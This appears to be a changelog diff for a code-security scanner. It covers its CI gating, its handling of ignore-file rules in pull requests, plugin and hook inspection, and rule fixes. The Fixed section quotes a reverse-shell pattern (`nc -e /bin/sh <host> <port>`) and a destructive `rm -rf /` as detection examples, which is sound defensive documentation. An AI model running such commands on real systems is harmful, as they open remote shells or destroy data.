@@ -33,6 +33,12 @@ existed are gone.
   are not compared with new ones, so check your number if you use a threshold.
   `audit`, `score` and `red-team` pass at 75 or more, so they now exit 1 when there is
   a critical finding, as `ci` does.
+- **`ci` refuses a setting it does not know.** `--fail-on hihg` could print PASS. It
+  now stops with an error, and `HIGH` means `high`.
+- **A pull request can no longer hide its own code from `ci --base-report`.** Rules it
+  adds to `.ship-safeignore`, `.gitignore` or the policy file are not used and are
+  named. Make a new base report with this version, because an old one does not hold
+  the rules.
 - An agent hook in `audit` and `ci` is rated by what it does, as in `trust`. One
   that runs as the session starts is still critical.
 - Secrets in tests are medium at most, and in documentation high at most. Every
@@ -46,6 +52,11 @@ existed are gone.
 - `rk_live_` Stripe keys are critical. `NODE_TLS_REJECT_UNAUTHORIZED=0` still is.
 
 ### Added
+- **`trust` reads the plugins and skills a repository offers to install,** with their
+  hooks, commands and servers. Before, it gave such a repository a green tick without
+  a word about them. It also reads the file an `.envrc` loads.
+- **`ci` names the code it did not check or count,** such as `build/`, `vendor/`, `docs/`
+  and tests, and lists every finding that fails the check, up to 50.
 - **[Real-app benchmark](benchmarks/real-apps/):** 22 pinned apps with a label and
   a reason for every critical, and the results on apps the rules had not met.
 - **PHP:** request values are followed inside a file to SQL, shell commands,
@@ -122,6 +133,15 @@ existed are gone.
   itself, in CI.
 
 ### Fixed
+- **Text about an attack was called the attack:** a hook that blocks `rm -rf /`, a
+  README that says a command is blocked, a printed install tip, and a script that a
+  help text names. A security handbook now gets one medium per file. An order in plain
+  prose stays critical in any file.
+- `nc -e /bin/sh <host> <port>` was not seen as a reverse shell.
+- PHP: a value used in the `else` of a failed check, or picked by an allow list, was
+  critical. So was a value that only looks something up in Python (`d['a'].get(name)`),
+  and a CI secret that says it is for tests.
+- `ci` showed `../file` in a pull request when it ran from another folder.
 - Honest setups are rated lower in `trust`: a task that starts a known build tool, an
   MCP server in the repository whose script was read, `docker --version`.
 - **A `return` a few lines up made live code look unreachable,** so a real hole could
